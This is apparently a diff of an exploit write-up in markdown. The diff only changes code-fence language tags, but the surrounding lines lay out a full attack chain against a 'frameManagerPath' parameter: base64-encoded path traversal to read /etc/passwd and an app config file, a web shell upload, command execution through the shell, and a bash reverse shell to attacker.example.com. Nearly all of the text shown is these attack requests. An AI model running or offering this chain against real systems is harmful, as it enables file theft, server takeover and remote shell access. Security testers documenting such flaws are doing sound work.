@@ -29,7 +29,7 @@ endpoint reaches and executes it.
 
 ## Example Requests
 
-```
+```http
 GET /page?frameManagerPath=L3BhdGgvdG8vZmlsZS5qcw== HTTP/1.1
 Host: target.example.com
 # Decode: L3BhdGgvdG8vZmlsZS5qcw== → /path/to/file.js
@@ -37,7 +37,7 @@ Host: target.example.com
 
 Confirm arbitrary file read:
 
-```
+```text
 # Encode /etc/passwd: L2V0Yy9wYXNzd2Q=
 GET /page?frameManagerPath=L2V0Yy9wYXNzd2Q= HTTP/1.1
 Host: target.example.com
@@ -45,7 +45,7 @@ Host: target.example.com
 
 Upload web shell:
 
-```
+```http
 POST /upload HTTP/1.1
 Host: target.example.com
 Content-Type: multipart/form-data; boundary=----Boundary
@@ -63,7 +63,7 @@ Content-Type: application/octet-stream
 
 Reach shell through traversal:
 
-```
+```text
 # Encode /wwwroot/uploads/shell.php: L3d3d3Jvb3QvdXBsb2Fkcy9zaGVsbC5waHA=
 GET /page?frameManagerPath=L3d3d3Jvb3QvdXBsb2Fkcy9zaGVsbC5waHA=&cmd=id HTTP/1.1
 Host: target.example.com
@@ -73,7 +73,7 @@ Host: target.example.com
 
 ## Validation
 
-```
+```http
 GET /page?frameManagerPath=L2V0Yy9hcHAvY29uZmlnLnBocA==&cmd=cat+/etc/app/config.php HTTP/1.1
 GET /page?frameManagerPath=L3d3d3Jvb3QvdXBsb2Fkcy9zaGVsbC5waHA=&cmd=bash+-i+>%26+/dev/tcp/attacker.example.com/4444+0>%261 HTTP/1.1
 ```
